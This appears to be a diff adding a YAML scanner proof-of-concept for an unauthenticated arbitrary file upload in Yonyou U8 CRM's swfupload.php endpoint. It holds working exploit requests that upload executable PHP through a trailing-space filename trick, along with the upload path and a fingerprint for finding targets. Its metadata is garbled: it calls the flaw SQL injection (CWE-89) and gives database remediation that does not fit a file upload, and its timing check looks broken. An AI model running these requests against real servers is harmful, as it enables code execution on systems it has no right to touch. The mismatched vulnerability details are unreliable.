@@ -1,0 +1,92 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0296
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /ajax/swfupload.php?DontCheckLogin=1&vname=file
+    Headers: 'Content-Type: multipart/form-data; boundary=---------------------------269520967239406871642430066855'
+    PostData: |-
+      -----------------------------269520967239406871642430066855
+      Content-Disposition: form-data; name="file"; filename="%s.php "
+      Content-Type: application/octet-stream
+
+      <?phpinfo();1;unlink(__FILE__);?>
+      -----------------------------269520967239406871642430066855
+      Content-Disposition: form-data; name="upload"
+
+      upload
+      -----------------------------269520967239406871642430066855--
+    AdditionalParams: ""
+    Remark: 第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /ajax/swfupload.php?DontCheckLogin=1&vname=file
+    Headers: 'Content-Type: multipart/form-data; boundary=---------------------------269520967239406871642430066855'
+    PostData: |-
+      -----------------------------269520967239406871642430066855
+      Content-Disposition: form-data; name="file"; filename="%s.php "
+      Content-Type: application/octet-stream
+
+      <?phpinfo();sleep(8);unlink(__FILE__);?>
+      -----------------------------269520967239406871642430066855
+      Content-Disposition: form-data; name="upload"
+
+      upload
+      -----------------------------269520967239406871642430066855--
+    AdditionalParams: ""
+    Remark: 第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友crm-swfupload接口存在任意文件上传漏洞
+    Description: "```\nPOST /ajax/swfupload.php?DontCheckLogin=1&vname=file HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2\nAccept-Encoding: gzip, deflate\nContent-Type: multipart/form-data; boundary=---------------------------269520967239406871642430066855\nContent-Length: 355\n\n-----------------------------269520967239406871642430066855\nContent-Disposition: form-data; name=\"file\"; filename=\"%s.php \"\nContent-Type: application/octet-stream\n\n<?phpinfo();sleep(8);unlink(__FILE__);?>\n-----------------------------269520967239406871642430066855\nContent-Disposition: form-data; name=\"upload\"\n\nupload\n-----------------------------269520967239406871642430066855--\n```\n![image](https://github.com/wy876/POC/assets/139549762/dc0c03e9-ad57-4baa-bc90-48e9222bccba)\n\n文件路径：`http://127.0.0.1/tmpfile/{{path}}.tmp.php`\n【判定依据（耗时基线）】第二步带延时 payload（`sleep(8)`），耗时 ≥ 第一步基线耗时 + 8000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。\n目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。"
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+    AffectedProducts: 指纹：body="用友U8CRM"
+  en:
+    Name: Yonyou CRM swfupload Endpoint Arbitrary File Upload Vulnerability
+    Description: "```\nPOST /ajax/swfupload.php?DontCheckLogin=1&vname=file HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2\nAccept-Encoding: gzip, deflate\nContent-Type: multipart/form-data; boundary=---------------------------269520967239406871642430066855\nContent-Length: 355\n\n-----------------------------269520967239406871642430066855\nContent-Disposition: form-data; name=\"file\"; filename=\"%s.php \"\nContent-Type: application/octet-stream\n\n<?phpinfo();sleep(8);unlink(__FILE__);?>\n-----------------------------269520967239406871642430066855\nContent-Disposition: form-data; name=\"upload\"\n\nupload\n-----------------------------269520967239406871642430066855--\n```\n![image](https://github.com/wy876/POC/assets/139549762/dc0c03e9-ad57-4baa-bc90-48e9222bccba)\n\nFile path: `http://127.0.0.1/tmpfile/{{path}}.tmp.php`\n[Judgment basis (timing baseline)] The second step carries a time-delay payload (`sleep(8)`), and it is judged when the elapsed time ≥ the first-step baseline elapsed time + 8000ms. The measured elapsed time of the **non-injected request** in the same scan is used as the baseline, adapting to the target and network (a fixed absolute threshold would definitely cause false positives on slow networks).\nTarget-side caching/rate limiting/jitter can interfere; the payload's database dialect must match the target."
+    Solution: Use parameterized queries/prepared statements; validate input by type and whitelist; grant database accounts least privilege; apply rate limiting and timeout controls to the endpoint (to reduce the impact of heavy-payload injection).
+    AffectedProducts: 'Fingerprint: body="用友U8CRM"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
